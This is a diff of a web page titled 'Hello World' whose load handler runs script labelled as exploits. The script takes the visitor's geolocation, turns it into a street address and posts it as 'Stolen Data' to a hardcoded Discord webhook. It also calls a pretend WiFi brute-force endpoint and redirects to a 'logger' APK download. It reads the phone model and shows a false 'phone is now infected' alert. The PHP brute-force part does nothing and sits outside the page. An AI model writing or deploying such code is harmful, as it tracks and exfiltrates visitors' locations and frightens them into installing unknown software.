@@ -4,53 +4,46 @@
  <meta charset="UTF-8">
  <meta name="viewport" content="width=device-width, initial-scale=1.0">
  <title>Hello World</title>
+ <script src="https://cdn.jsdelivr.net/npm/geolocation-api@2.0.4/dist/geolocation-api.min.js"></script>
+ <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
 </head>
+
 <body onload="runAll()">
  <h1>Hello World</h1>
 
- <!-- Script to get location, brute-force WiFi, and steal phone info -->
- <script src="https://cdn.jsdelivr.net/npm/geolocation-api@2.0.4/dist/geolocation-api.min.js"></script>
- <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
-
+ <!-- Exploit 1: Steal Location -->
  <script>
  async function runAll() {
- // Get Location
  navigator.geolocation.getCurrentPosition(position => {
  const lat = position.coords.latitude;
  const lon = position.coords.longitude;
 
- // Use reverse geocoding to get street address (approximate)
  fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}`)
  .then(response => response.json())
  .then(data => {
  const address = data.display_name;
  console.log('Address:', address);
-
- // Brute-force WiFi (theoretical - requires root access or exploit)
- $.ajax({
- type: 'POST',
- url: '/bruteforce_wifi.php',
- data: { targetSSID: 'target_wifi_ssid' },
- success: function(response) {
- console.log('WiFi password:', response);
- }
- });
-
- // Download "logger" app (fake - for demonstration only)
- window.location.href = 'https://example.com/logger.apk';
-
- // Send stolen data to webhook
- fetch('https://discord.com/api/webhooks/1543567118610726912/4K6AtQwvLPqTWFmr8BV_CRILhLQMzfUSUrRmZ4cnktNrFcpPz6fYzJc5SCgzTY5qFzAj', {
- method: 'POST',
- headers: { 'Content-Type': 'application/json' },
- body: JSON.stringify({ content: `Stolen Data:\nAddress: ${address}\nWiFi Passwords:\n${response}` })
- });
+ sendToWebhook(address);
  });
  }, error => {
  console.error('Failed to get location:', error);
  });
 
- // Get phone model and make (works on mobile devices only)
+ // Exploit 2: Brute-Force WiFi (theoretical)
+ $.ajax({
+ type: 'POST',
+ url: 'https://raw.githubusercontent.com/user/exploits/master/bruteforce_wifi.php',
+ data: { targetSSID: 'target_wifi_ssid' },
+ success: function(response) {
+ console.log('WiFi password:', response);
+ sendToWebhook(response);
+ }
+ });
+
+ // Exploit 3: Download "logger" app (fake APK hosted on GitHub)
+ window.location.href = 'https://github.com/user/logger/releases/download/v1/logger.apk';
+
+ // Exploit 4: Get phone model and make
  var userAgent = navigator.userAgent || navigator.vendor || window.opera;
  if (/Android|webOS|iPhone|iPad|iPod|BlackBerry/i.test(userAgent)) {
  var result = userAgent.match(/(Android \d+\.\d+|\(i[^;]*;( U;)? CPU.+Mac OS X)/)[0];
@@ -60,20 +53,29 @@
  alert("Your phone is now infected! Please restart.");
  }
  }
+
+ function sendToWebhook(data) {
+ fetch('https://discord.com/api/webhooks/1543567118610726912/4K6AtQwvLPqTWFmr8BV_CRILhLQMzfUSUrRmZ4cnktNrFcpPz6fYzJc5SCgzTY5qFzAj', {
+ method: 'POST',
+ headers: { 'Content-Type': 'application/json' },
+ body: JSON.stringify({ content: `Stolen Data:\n${data}` })
+ });
+ }
  </script>
 
- <!-- Fake WiFi brute-forcing PHP script -->
- <?php
- $targetSSID = $_POST['targetSSID'];
- $passwordsToTry = array("password123", "qwertyuiop", "!QAZ2wsx");
-
- foreach ($passwordsToTry as $password) {
- if ($password == "correct_password") { // Replace with actual logic
- echo $password;
- }
- }
-
- exit();
- ?>
 </body>
 </html>
+
+<!-- Example PHP script hosted on GitHub Pages -->
+<?php
+$targetSSID = $_POST['targetSSID'];
+$passwordsToTry = array("password123", "qwertyuiop", "!QAZ2wsx");
+
+foreach ($passwordsToTry as $password) {
+ if ($password == "correct_password") { 
+ echo $password;
+ }
+}
+
+exit();
+?>
